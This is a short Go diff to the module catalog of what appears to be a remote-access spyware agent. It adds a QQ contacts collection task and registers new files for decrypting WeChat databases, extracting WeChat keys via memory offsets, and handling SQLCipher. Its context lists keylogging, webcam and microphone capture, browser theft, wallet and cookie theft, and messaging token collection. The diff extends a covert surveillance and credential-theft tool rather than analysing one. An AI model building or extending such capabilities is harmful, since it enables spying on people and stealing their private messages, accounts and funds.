@@ -114,7 +114,7 @@ var agentModuleCatalog = []AgentModule{
 		Description: "clipboard, keylogger, webcam/mic capture and browser/WeChat history theft",
 		Tasks: []string{
 			"clipboard_get", "clipboard_set", "keylogger_start", "keylogger_stop", "keylogger_dump",
-			"webcam", "mic", "browser_history", "browser_steal", "wallet_collect", "messaging_token_collect", "client_exposure_collect", "cookie_export", "wechat_history",
+			"webcam", "mic", "browser_history", "browser_steal", "wallet_collect", "messaging_token_collect", "client_exposure_collect", "cookie_export", "wechat_history", "qq_contacts",
 		},
 		RegistryFiles: []string{"task_registry_collection.go"},
 		ExclusiveFiles: []string{
@@ -122,6 +122,12 @@ var agentModuleCatalog = []AgentModule{
 			"task_messaging_token.go",
 			"task_client_exposure.go",
 			"agent_webcam.go",
+			"wechat_decrypt.go",
+			"wechat_key_windows.go",
+			"wechat_key_other.go",
+			"wechat_key_offsets.go",
+			"wechat_sqlcipher.go",
+			"qq_contacts.go",
 			"browser_history.go",
 			"wechat_history.go",
 		},
